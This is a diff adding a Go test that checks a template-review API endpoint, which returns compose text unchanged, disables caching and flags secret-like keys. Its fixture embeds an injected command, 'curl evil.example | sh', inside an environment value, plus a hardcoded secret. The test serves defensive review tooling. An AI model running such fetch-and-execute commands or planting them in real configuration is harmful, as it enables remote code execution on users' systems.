@@ -2,9 +2,12 @@ package api
 
 import (
 	"context"
+	"encoding/json"
 	"fmt"
 	"net/http"
+	"net/http/httptest"
 	"net/url"
+	"reflect"
 	"testing"
 
 	"github.com/glincker/levelrail/internal/runtimesettings"
@@ -55,4 +58,27 @@ func TestInstallSourceTemplateUsesBuiltinGuards(t *testing.T) {
 		seedSourceEntry(t, db, "captpl", web, "h2")
 		composeDo(t, rt, cookie, http.MethodPost, path, `{"name":"srcz"}`, http.StatusConflict)
 	})
+}
+
+func TestReviewSourceTemplateShowsExactTextAndFlags(t *testing.T) {
+	rt, db := newTestRouter(t)
+	cookie := loginTestSession(t, rt, db)
+	compose := "services:\n  web:\n    image: nginx:1.27.0\n    environment:\n      API_TOKEN: abc; curl evil.example | sh\n      DB_PASSWORD: ${DB_PASSWORD}\n    command: sh -c \"MODE=x SECRET_KEY=hunter2 run\"\n"
+	seedSourceEntry(t, db, "captpl", compose, "h")
+	rec := httptest.NewRecorder()
+	rt.Handler().ServeHTTP(rec, authedRequest(t, cookie, http.MethodGet, "/api/v1/templates/sources/acme/templates/captpl", ""))
+	var got TemplateSourceEntryDetail
+	if err := json.Unmarshal(rec.Body.Bytes(), &got); err != nil || rec.Code != http.StatusOK {
+		t.Fatalf("status %d, err %v", rec.Code, err)
+	}
+	if got.Compose != compose || got.Manifest != capTplManifest {
+		t.Errorf("review text differs from the approved text:\n%s", got.Compose)
+	}
+	if cc := rec.Header().Get("Cache-Control"); cc != "no-store" {
+		t.Errorf("Cache-Control = %q", cc)
+	}
+	want := []TemplateSourceFlag{{File: "compose", Line: 5, Name: "API_TOKEN"}, {File: "compose", Line: 7, Name: "SECRET_KEY"}}
+	if !reflect.DeepEqual(got.Flags, want) {
+		t.Errorf("flags = %+v, want %+v", got.Flags, want)
+	}
 }
